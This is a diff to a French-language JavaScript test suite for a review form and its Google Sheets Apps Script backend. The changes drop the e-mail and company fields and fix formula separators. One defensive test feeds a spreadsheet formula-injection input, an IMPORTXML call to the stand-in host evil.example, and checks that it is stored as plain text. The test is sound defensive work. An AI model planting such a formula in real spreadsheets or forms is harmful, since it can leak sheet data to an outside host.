@@ -25,7 +25,6 @@ const API = "https://script.google.com/macros/s/AKfycbx_EXEMPLE_exemple_12345678
 const CFG = { API_URL: API };
 /* Ce que le formulaire envoie : ni e-mail ni société. */
 const REVIEW = { first_name: "Marie", last_name: "D.", rating: 5, title: "", comment: "Très bonne formation.", consent: true };
-const OLD_REVIEW = Object.assign({}, REVIEW, { email: "marie@exemple.be", company: "" });
 
 test("client : adresse acceptée uniquement si c'est un script Google déployé (…/macros/s/…/exec)", () => {
   assert.equal(A.endpoint(CFG), API);
@@ -51,24 +50,6 @@ test("client : envoi en POST « text/plain » (sans pré-vérification CORS), re
   assert.equal(body.consent, true);
 });
 
-test("client : feuille gardant l'ancien script (e-mail exigé) → l'avis repart une seule fois avec l'adresse de service", async () => {
-  const bodies = [];
-  const answers = (list) => (url, init) => { bodies.push(JSON.parse(init.body)); return fakeFetch(200, list[bodies.length - 1])(url, init); };
-  const ok = await A.submit({ config: CFG, review: REVIEW, fetch: answers([{ status: "invalid", fields: { email: "invalid" } }, { status: "ok", reference: "WS-2026-AB2CD" }]) });
-  assert.deepEqual(ok, { kind: "ok", reference: "WS-2026-AB2CD" });
-  assert.equal(bodies.length, 2);
-  assert.ok(!("email" in bodies[0]), "premier envoi sans e-mail");
-  assert.match(bodies[1].email, /^info\+avis-[a-z0-9]{1,6}@wisysafety\.be$/, "adresse de Wisy Safety, jamais celle d'un client");
-  bodies.length = 0;
-  const refused = { status: "invalid", fields: { email: "invalid", comment: "too_short" } };
-  assert.equal((await A.submit({ config: CFG, review: REVIEW, fetch: answers([refused]) })).kind, "invalid", "autre erreur : aucun second envoi");
-  assert.equal(bodies.length, 1);
-  bodies.length = 0;
-  const still = { status: "invalid", fields: { email: "invalid" } };
-  assert.equal((await A.submit({ config: CFG, review: REVIEW, fetch: answers([still, still]) })).kind, "invalid", "jamais de boucle");
-  assert.equal(bodies.length, 2);
-});
-
 test("client : lecture des avis en GET ; seuls les champs publics sont gardés, avis incomplets écartés", async () => {
   const seen = {};
   const r = await A.list({ config: CFG, fetch: fakeFetch(200, {
@@ -84,7 +65,7 @@ test("client : lecture des avis en GET ; seuls les champs publics sont gardés, 
   assert.equal(seen.init.body, undefined);
   assert.equal(r.kind, "ok");
   assert.equal(r.reviews.length, 2);
-  assert.deepEqual(Object.keys(r.reviews[0]).sort(), ["comment", "company", "date", "first_name", "last_name", "rating", "reference", "title"]);
+  assert.deepEqual(Object.keys(r.reviews[0]).sort(), ["comment", "date", "first_name", "last_name", "rating", "reference", "title"]);
   assert.equal(r.reviews[1].date, null, "date impossible → pas de date");
   assert.deepEqual(r.stats, { count: 3, average: 4.67 });
   assert.equal(A.normalizeList({ status: "ok", reviews: [], stats: { count: 0, average: null } }).stats, null);
@@ -108,7 +89,7 @@ test("client : feuille absente, erreurs et pannes → états explicites, jamais 
   assert.equal((await A.list({ config: CFG, fetch: fakeFetch(200, "<html>connexion Google</html>") })).kind, "unavailable");
   assert.equal((await A.list({ config: CFG, fetch: () => Promise.reject(new Error("réseau")) })).kind, "unavailable");
   assert.equal((await A.submit({ config: CFG, review: REVIEW, fetch: fakeFetch(500, "") })).kind, "unavailable");
-  assert.deepEqual(await A.submit({ config: CFG, review: REVIEW, fetch: fakeFetch(200, { status: "invalid", fields: { email: "invalid", evil: "x" } }) }), { kind: "invalid", fields: { email: "invalid" } });
+  assert.deepEqual(await A.submit({ config: CFG, review: REVIEW, fetch: fakeFetch(200, { status: "invalid", fields: { title: "too_long", evil: "x" } }) }), { kind: "invalid", fields: { title: "too_long" } });
   assert.equal((await A.submit({ config: CFG, review: REVIEW, fetch: fakeFetch(200, { status: "rate_limited", retryAfter: 5 }) })).retryAfter, 60);
   assert.equal((await A.submit({ config: CFG, review: REVIEW, fetch: fakeFetch(200, { status: "ok", reference: "<b>x</b>" }) })).reference, null, "référence inattendue ignorée");
 });
@@ -211,25 +192,27 @@ function loadScript(opts) {
   const get = () => JSON.parse(ctx.doGet({ parameter: {} }).text);
   return { ctx, ss, sheets, cache, mails, alerts, toasts, formulas, post, get, fileName: () => fileName };
 }
-const HEADER = ["Reçu le", "Statut", "Note", "Prénom", "Nom", "Société / fonction", "Titre", "Avis", "E-mail (jamais publié)", "Publié le", "Référence"];
+const HEADER = ["Reçu le", "Statut", "Note", "Prénom", "Nom", "Titre", "Avis", "Publié le", "Référence"];
 const avisSheet = (s) => s.sheets.find((x) => x.getName() === "Avis");
 const rowsOf = (sheet) => sheet.grid.filter((r) => r.some((v) => v !== "" && v != null));
 
-test("script Google : « Préparer la feuille » — fichier renommé, onglet « Avis » à 11 colonnes, tableau de bord, relançable", () => {
+test("script Google : « Préparer la feuille » — fichier renommé, onglet « Avis » à 9 colonnes, tableau de bord, relançable", () => {
   const s = loadScript();
   s.ctx.installer();
   assert.equal(s.fileName(), "Avis - Wisy Safety");
   const sheet = avisSheet(s);
   assert.ok(sheet, "« Feuille 1 » vide renommée « Avis »");
   assert.equal(s.sheets.length, 2, "Avis + Tableau de bord");
-  assert.deepEqual(sheet.grid[0].slice(0, 11), HEADER);
-  assert.equal(sheet.getMaxColumns(), 11, "la feuille s'arrête à la dernière colonne utile");
+  assert.deepEqual(sheet.grid[0], HEADER);
+  assert.equal(sheet.getMaxColumns(), 9, "la feuille s'arrête à la dernière colonne utile");
   assert.equal(sheet.rules.length, 5, "couleurs : 3 statuts + ligne en attente + ligne refusée");
-  assert.ok(s.formulas.some((f) => /^=COUNTIF\('Avis'!\$B\$2:\$B,"Confirmé"\)$/.test(f)), "compteur des avis publiés");
-  assert.ok(s.formulas.some((f) => /AVERAGEIF\('Avis'!\$B\$2:\$B,"Confirmé",'Avis'!\$C\$2:\$C\)/.test(f)), "note moyenne publiée");
-  assert.ok(s.formulas.some((f) => /SPARKLINE/.test(f)), "barres de répartition des notes");
+  assert.ok(s.formulas.some((f) => /^=COUNTIF\('Avis'!\$B\$2:\$B;"Confirmé"\)$/.test(f)), "compteur des avis publiés");
+  // Feuille réglée en français : un séparateur « , » hors des guillemets donne #ERROR! dans Google Sheets.
+  s.formulas.forEach((f) => assert.ok(!f.replace(/"[^"]*"/g, "").includes(","), "séparateur « ; » attendu : " + f));
+  assert.ok(s.formulas.some((f) => /AVERAGEIF\('Avis'!\$B\$2:\$B;"Confirmé";'Avis'!\$C\$2:\$C\)/.test(f)), "note moyenne publiée");
+  assert.ok(s.formulas.some((f) => /REPT\("█";/.test(f)), "barres de répartition des notes");
   s.ctx.installer();
-  assert.deepEqual(avisSheet(s).grid[0].slice(0, 11), HEADER, "relancé : rien n'est dupliqué");
+  assert.deepEqual(avisSheet(s).grid[0], HEADER, "relancé : rien n'est dupliqué");
   assert.match(s.alerts[0], /Feuille prête/);
   assert.match(read("google-sheets/avis.gs"), /^\/\*\*\s*\n \* @OnlyCurrentDoc/, "accès limité à la feuille elle-même");
 });
@@ -244,7 +227,7 @@ test("script Google : un avis envoyé arrive « En attente » avec sa référenc
   assert.equal(rows.length, 2);
   const row = rows[1];
   assert.ok(row[0] instanceof Date, "Reçu le = date et heure");
-  assert.deepEqual(row.slice(1, 11), ["En attente", 5, "Marie", "Dubois", "", "Super", "Très bonne formation.", "", "", r.reference]);
+  assert.deepEqual(row.slice(1), ["En attente", 5, "Marie", "Dubois", "Super", "Très bonne formation.", "", r.reference]);
   assert.deepEqual(s.get(), { status: "ok", stats: { count: 0, average: null }, reviews: [] }, "en attente = invisible sur le site");
   assert.equal(s.mails.length, 1);
   assert.equal(s.mails[0].to, "info@wisysafety.be");
@@ -255,33 +238,46 @@ test("script Google : un avis envoyé arrive « En attente » avec sa référenc
   assert.doesNotMatch(s.mails[0].o.htmlBody, /<script/i);
 });
 
-test("script Google : e-mail et société encore acceptés (page gardée en cache par un navigateur)", () => {
+test("script Google : e-mail et société ignorés s'ils arrivent encore (ancienne page gardée par un navigateur)", () => {
   const s = loadScript();
   s.ctx.installer();
-  const r = s.post(Object.assign({}, OLD_REVIEW, { company: "Entreprise X" }));
-  assert.deepEqual(rowsOf(avisSheet(s))[1].slice(1, 11), ["En attente", 5, "Marie", "D.", "Entreprise X", "", "Très bonne formation.", "marie@exemple.be", "", r.reference]);
-  assert.match(s.mails[0].body, /Société \/ fonction : Entreprise X[\s\S]*E-mail \(jamais publié\) : marie@exemple\.be/);
-  assert.equal(s.mails[0].o.replyTo, "marie@exemple.be");
+  const r = s.post(Object.assign({}, REVIEW, { email: "marie@exemple.be", company: "Entreprise X" }));
+  assert.equal(r.status, "ok");
+  assert.deepEqual(rowsOf(avisSheet(s))[1].slice(1), ["En attente", 5, "Marie", "D.", "", "Très bonne formation.", "", r.reference]);
+  assert.doesNotMatch(JSON.stringify(s.mails), /marie@exemple|Entreprise X/, "ni dans la feuille, ni dans l'e-mail à l'équipe");
 });
 
-test("script Google : « Confirmé » publie (Publié le rempli tout seul), « Refusé » / « En attente » retirent ; jamais l'e-mail", () => {
+test("script Google : anciennes colonnes e-mail et société encore dans une feuille → ni recréées, ni lues, ni publiées", () => {
+  const OLD_HEADER = ["Reçu le", "Statut", "Note", "Prénom", "Nom", "Société / fonction", "Titre", "Avis", "E-mail (jamais publié)", "Publié le", "Référence"];
+  const sheet = fakeSheet("Avis", [OLD_HEADER,
+    [new Date("2026-09-01T10:00:00Z"), "Confirmé", 5, "Marie", "D.", "Entreprise X", "", "Très bien.", "marie@exemple.be", "01/09/2026", "WS-2026-BBBBB"]]);
+  const s = loadScript({ sheets: [sheet] });
+  s.ctx.installer();
+  assert.deepEqual(sheet.grid[0], OLD_HEADER, "la préparation n'efface aucune colonne");
+  assert.deepEqual(s.get().reviews, [{ reference: "WS-2026-BBBBB", first_name: "Marie", last_name: "D.", rating: 5, title: null, comment: "Très bien.", date: "2026-09-01" }]);
+  sheet.deleteColumns(9, 1); sheet.deleteColumns(6, 1);                // colonnes supprimées à la main dans la feuille
+  s.ctx.installer();
+  assert.deepEqual(sheet.grid[0], HEADER, "elles ne reviennent pas");
+  assert.equal(s.post(REVIEW).status, "ok");
+});
+
+test("script Google : « Confirmé » publie (Publié le rempli tout seul), « Refusé » / « En attente » retirent", () => {
   const s = loadScript();
   s.ctx.installer();
-  s.post(OLD_REVIEW);
-  s.post(Object.assign({}, OLD_REVIEW, { email: "paul@exemple.be", first_name: "Paul", rating: 3, comment: "Correct." }));
+  s.post(REVIEW);
+  s.post(Object.assign({}, REVIEW, { first_name: "Paul", rating: 3, comment: "Correct." }));
   const sheet = avisSheet(s);
   assert.equal(s.get().reviews.length, 0);
   s.get();                                                             // liste vide mise en cache
   sheet.getRange(2, 2).setValue("Confirmé");
   s.ctx.onEdit({ range: sheet.getRange(2, 2) });                       // la liste déroulante déclenche onEdit
-  const pub = sheet.grid[1][9];
+  const pub = sheet.grid[1][7];
   assert.ok(pub instanceof Date, "« Publié le » rempli au passage à Confirmé");
   assert.equal(s.ctx.Utilities.formatDate(pub, "Europe/Brussels", "yyyy-MM-dd"), "2026-10-14");
   const out = s.get();
   assert.equal(out.reviews.length, 1, "le cache est renouvelé à chaque modification de la feuille");
-  assert.deepEqual(out.reviews[0], { reference: sheet.grid[1][10], first_name: "Marie", last_name: "D.", company: null, rating: 5, title: null, comment: "Très bonne formation.", date: "2026-10-14" });
+  assert.deepEqual(out.reviews[0], { reference: sheet.grid[1][8], first_name: "Marie", last_name: "D.", rating: 5, title: null, comment: "Très bonne formation.", date: "2026-10-14" });
   assert.deepEqual(out.stats, { count: 1, average: 5 });
-  assert.doesNotMatch(s.ctx.doGet().text, /@/, "aucune adresse e-mail ne sort de la feuille");
   sheet.getRange(3, 2).setValue("confirmé"); s.ctx.onEdit({ range: sheet.getRange(3, 2) });
   assert.deepEqual(s.get().stats, { count: 2, average: 4 });
   sheet.getRange(2, 2).setValue("Refusé"); s.ctx.onEdit({ range: sheet.getRange(2, 2) });
@@ -292,9 +288,9 @@ test("script Google : « Confirmé » publie (Publié le rempli tout seul), « R
 
 test("script Google : menu « Publier les avis sélectionnés » ; ordre du plus récent au plus ancien ; date « Publié le » modifiable", () => {
   const sheet = fakeSheet("Avis", [HEADER,
-    [new Date("2025-03-01T10:00:00Z"), "En attente", 4, "Ancien", "", "", "", "Avis ancien.", "a@x.be", "", "WS-2025-AAAAA"],
-    [new Date("2026-09-01T10:00:00Z"), "En attente", 5, "Récent", "", "", "", "Avis récent.", "b@x.be", "", "WS-2026-BBBBB"],
-    [new Date("2026-09-02T10:00:00Z"), "Confirmé", 5, "Daté", "", "", "", "Avis daté à la main.", "c@x.be", "03/09/2025", "WS-2026-CCCCC"]
+    [new Date("2025-03-01T10:00:00Z"), "En attente", 4, "Ancien", "", "", "Avis ancien.", "", "WS-2025-AAAAA"],
+    [new Date("2026-09-01T10:00:00Z"), "En attente", 5, "Récent", "", "", "Avis récent.", "", "WS-2026-BBBBB"],
+    [new Date("2026-09-02T10:00:00Z"), "Confirmé", 5, "Daté", "", "", "Avis daté à la main.", "03/09/2025", "WS-2026-CCCCC"]
   ], { selection: [[2, 2]] });
   const s = loadScript({ sheets: [sheet] });
   s.ctx.publierLaSelection();
@@ -308,22 +304,21 @@ test("script Google : menu « Publier les avis sélectionnés » ; ordre du plus
 test("script Google : textes écrits tels quels — jamais une formule, un nombre ou une date (injection)", () => {
   const s = loadScript();
   s.ctx.installer();
-  s.post(Object.assign({}, REVIEW, { comment: "=IMPORTXML(\"https://evil.example\",\"//a\")", title: "+33 123", company: "-1", last_name: "@moi" }));
+  s.post(Object.assign({}, REVIEW, { comment: "=IMPORTXML(\"https://evil.example\",\"//a\")", title: "+33 123", last_name: "@moi" }));
   const sheet = avisSheet(s);
-  const raw = sheet.writes.filter((x) => typeof x === "string" && /IMPORTXML|\+33|^'-1$|@moi/.test(x));
-  assert.ok(raw.length === 4 && raw.every((x) => x.charAt(0) === "'"), "apostrophe initiale sur chaque texte saisi : " + raw.join(" · "));
+  const raw = sheet.writes.filter((x) => typeof x === "string" && /IMPORTXML|\+33|@moi/.test(x));
+  assert.ok(raw.length === 3 && raw.every((x) => x.charAt(0) === "'"), "apostrophe initiale sur chaque texte saisi : " + raw.join(" · "));
   const row = rowsOf(sheet)[1];
-  assert.equal(row[7], "=IMPORTXML(\"https://evil.example\",\"//a\")", "affiché comme texte, jamais exécuté");
+  assert.equal(row[6], "=IMPORTXML(\"https://evil.example\",\"//a\")", "affiché comme texte, jamais exécuté");
 });
 
-test("script Google : revalidation serveur, champ piège, double envoi, limites par e-mail", () => {
+test("script Google : revalidation serveur, champ piège, double envoi", () => {
   const s = loadScript();
   s.ctx.installer();
   assert.deepEqual(s.post({}), { status: "invalid", fields: { first_name: "required", rating: "required", comment: "too_short", consent: "required" } });
   assert.equal(s.post(Object.assign({}, REVIEW, { rating: 6 })).fields.rating, "required");
   assert.equal(s.post(Object.assign({}, REVIEW, { consent: "true" })).fields.consent, "required", "consentement : vrai booléen seulement");
   assert.equal(s.post(Object.assign({}, REVIEW, { comment: "x".repeat(2001) })).fields.comment, "too_long");
-  assert.equal(s.post(Object.assign({}, REVIEW, { email: "a@b.c" })).fields.email, "invalid");
   assert.equal(s.post("pas du JSON").status, "invalid", "corps illisible : refus propre, sans plantage");
   assert.equal(s.post("[1,2]").status, "invalid");
   const bot = s.post(Object.assign({}, REVIEW, { website: "http://spam.example" }));
@@ -334,11 +329,6 @@ test("script Google : revalidation serveur, champ piège, double envoi, limites 
   assert.equal(b.reference, a.reference, "double clic : même référence, pas de doublon");
   assert.equal(rowsOf(avisSheet(s)).length, 2);
   assert.notEqual(s.post(Object.assign({}, REVIEW, { first_name: "Karim" })).reference, a.reference, "même texte, autre prénom : un autre avis");
-  ["Un.", "Deux.", "Trois."].forEach((c) => assert.equal(s.post(Object.assign({}, OLD_REVIEW, { comment: "Avis " + c })).status, "ok"));
-  const limited = s.post(Object.assign({}, OLD_REVIEW, { comment: "Avis quatre." }));
-  assert.equal(limited.status, "rate_limited", "3 envois par heure et par e-mail, quand il y en a un");
-  assert.ok(limited.retryAfter >= 60);
-  assert.equal(s.post(Object.assign({}, REVIEW, { comment: "Sans e-mail." })).status, "ok", "sans e-mail : seule la limite globale compte");
 });
 
 test("script Google : limite globale contre les robots ; e-mail en panne ou quota épuisé n'empêche jamais l'enregistrement", () => {
@@ -358,7 +348,7 @@ test("script Google : feuille absente → créée au premier avis ; statut incom
   const s = loadScript();
   assert.equal(s.get().status, "not_configured", "liste : feuille pas encore préparée");
   assert.equal(s.post(REVIEW).status, "ok", "le premier avis prépare la feuille");
-  assert.deepEqual(avisSheet(s).grid[0].slice(0, 11), HEADER);
+  assert.deepEqual(avisSheet(s).grid[0], HEADER);
   const sheet = avisSheet(s);
   sheet.getRange(2, 2).setValue("peut-être");
   s.ctx.onEdit({ range: sheet.getRange(2, 2) });
